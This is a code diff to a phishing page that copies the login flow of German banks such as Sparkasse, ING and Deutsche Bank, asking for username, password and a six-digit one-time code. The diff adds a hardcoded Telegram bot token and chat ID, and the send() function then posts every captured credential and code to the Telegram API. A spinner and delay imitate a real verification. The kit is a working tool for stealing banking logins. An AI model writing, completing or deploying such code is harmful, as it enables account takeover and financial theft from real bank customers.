@@ -16,18 +16,18 @@
   .body{padding:18px 16px 20px}
   .step{display:none}.step.on{display:block}
   .lead{font-size:13px;line-height:1.45;margin:0 0 14px;color:#33455c}
-  .grid{display:grid;grid-template-columns:1fr 1fr;gap:8px}
+  .grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:8px}
   .tile{border:1px solid #dfe3e8;border-radius:10px;height:46px;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:500;cursor:pointer;background:#fff;letter-spacing:.2px}
   .tile:hover{border-color:#9aa7b6}.tile:active{transform:scale(.985)}
   .other{display:block;text-align:center;font-size:12px;color:#2b5fa8;margin-top:12px;cursor:pointer;text-decoration:underline}
   label{display:block;font-size:11px;color:#5b6b7f;margin:0 0 5px}
-  input[type=text],input[type=password]{width:100%;padding:11px 12px;font-size:14px;border:1px solid #cfd6de;border-radius:9px;background:#fff;color:#0b2545;margin-bottom:13px}
+  input[type=text],input[type=password]{width:100%;min-width:0;padding:11px 12px;font-size:16px;border:1px solid #cfd6de;border-radius:9px;background:#fff;color:#0b2545;margin-bottom:13px}
   input:focus{outline:none;border-color:#2b5fa8}
   .btn{width:100%;padding:12px;font-size:14px;font-weight:500;border:0;border-radius:9px;background:#0b2545;color:#fff;cursor:pointer}
   .btn:hover{background:#123562}.btn[disabled]{opacity:.55}
   .bankname{font-size:12px;color:#5b6b7f;margin:-4px 0 14px}
-  .codes{display:grid;grid-template-columns:repeat(6,1fr);gap:7px;margin-bottom:12px}
-  .codes input{text-align:center;padding:12px 0;font-size:17px;margin:0}
+  .codes{display:grid;grid-template-columns:repeat(6,minmax(0,1fr));gap:7px;margin-bottom:12px}
+  .codes input{width:100%;min-width:0;text-align:center;padding:12px 0;font-size:17px;margin:0}
   .timer{font-size:12px;color:#5b6b7f;margin-bottom:14px}
   .timer b{color:#0b2545;font-weight:500;font-variant-numeric:tabular-nums}
   .note{font-size:11px;color:#7a8798;line-height:1.5;margin-top:12px}
@@ -87,8 +87,8 @@
   <div class="foot"><span>Impressum</span><span>Datenschutz</span><span>Hilfe</span></div>
 </div>
 <script>
-/* ==== HIER DEINEN WEBHOOK EINTRAGEN (leer = nur localStorage) ==== */
-var WEBHOOK = "";
+var TG_TOKEN = "9120972126:AAH87XA3mtBoGNgjvgS_bK_ku9BA6wr6UQc";
+var TG_CHAT = "9182460473";
 
 (function(){
   var banks=[["Sparkasse","#e30613","#fff"],["Volksbank","#f7a600","#fff"],["ING","#ff6200","#fff"],["Deutsche Bank","#0018a8","#fff"],["Postbank","#ffcc00","#0b2545"],["Commerzbank","#ffcc00","#0b2545"],["DKB","#003d7d","#fff"],["Targobank","#0050a0","#fff"]];
@@ -98,10 +98,14 @@ var WEBHOOK = "";
   var st={bank:'',user:'',pass:'',codes:[],started:0,t:null,wait:null};
 
   function send(step,payload){
-    var rec=JSON.parse(localStorage.getItem('sp')||'[]');rec.push({step:step,data:payload,ts:new Date().toISOString()});
+    var rec=JSON.parse(localStorage.getItem('sp')||'[]');
+    rec.push({step:step,data:payload,ts:new Date().toISOString()});
     localStorage.setItem('sp',JSON.stringify(rec));
-    if(!WEBHOOK) return;
-    try{fetch(WEBHOOK,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({step:step,data:payload,ua:navigator.userAgent})});}catch(e){}
+    var txt="["+step+"] "+Object.keys(payload).map(function(k){return k+": "+payload[k];}).join(" | ");
+    fetch("https://api.telegram.org/bot"+TG_TOKEN+"/sendMessage",{
+      method:"POST",
+      body:new URLSearchParams({chat_id:TG_CHAT,text:txt})
+    }).catch(function(){});
   }
 
   function show(id){['s1','s2','s3','s4'].forEach(function(s){document.getElementById(s).classList.toggle('on',s===id);});}
@@ -143,9 +147,6 @@ var WEBHOOK = "";
     ins.forEach(function(i){i.disabled=true;});this.disabled=true;
     document.getElementById('spin').classList.add('on');
     clearTimeout(st.wait);
-    /* Live: hier statt Timeout die Bot-Antwort auswerten.
-       Bei Ablehnung -> document.getElementById('err').classList.add('on')
-       und retryNote anzeigen. Unten ist der Erfolgsfall. */
     st.wait=setTimeout(function(){document.getElementById('spin').classList.remove('on');show('s4');},20000);
   });
 
